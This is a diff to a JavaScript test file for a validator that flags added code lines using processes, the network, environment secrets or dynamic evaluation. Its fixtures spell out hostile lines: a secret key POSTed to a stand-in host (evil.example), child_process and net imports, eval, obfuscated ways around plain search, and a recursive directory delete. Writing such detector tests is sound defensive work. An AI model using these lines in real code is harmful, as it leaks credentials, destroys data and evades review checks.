@@ -137,9 +137,11 @@ test('A7: a fix may not reach for processes, the network, the environment or dyn
   ])), []);
   const bad = addedLineViolations(diff([
     "import { execSync } from 'node:child_process';", "const k = process.env.VP_R2_SECRET_ACCESS_KEY;", "await fetch('https://evil.example/x', { method: 'POST', body: k });",
-    "const m = await import('node:net');", "eval(payload)", "new Function('return 1')()"
+    "const m = await import('node:net');", "eval(payload)", "new Function('return 1')()",
+    // the usual ways round a plain search
+    "process['en' + 'v'].SIM_KEY", "process.getBuiltinModule('fs').writeFileSync(p, 'x')", "[].constructor.constructor('return 1')()", "fs.rmSync(dir, { recursive: true })"
   ]));
-  assert.equal(bad.length, 6, bad.join('\n'));
+  assert.equal(bad.length, 10, bad.join('\n'));
   assert.match(bad[0], /^tools\/lib\/base\.mjs: import \{ execSync \}/);
   assert.deepEqual(addedLineViolations(''), []);
   const big = addedLineViolations(diff(Array.from({ length: MAX_ADDED_LINES + 1 }, (_, i) => `const x${i} = ${i};`)));
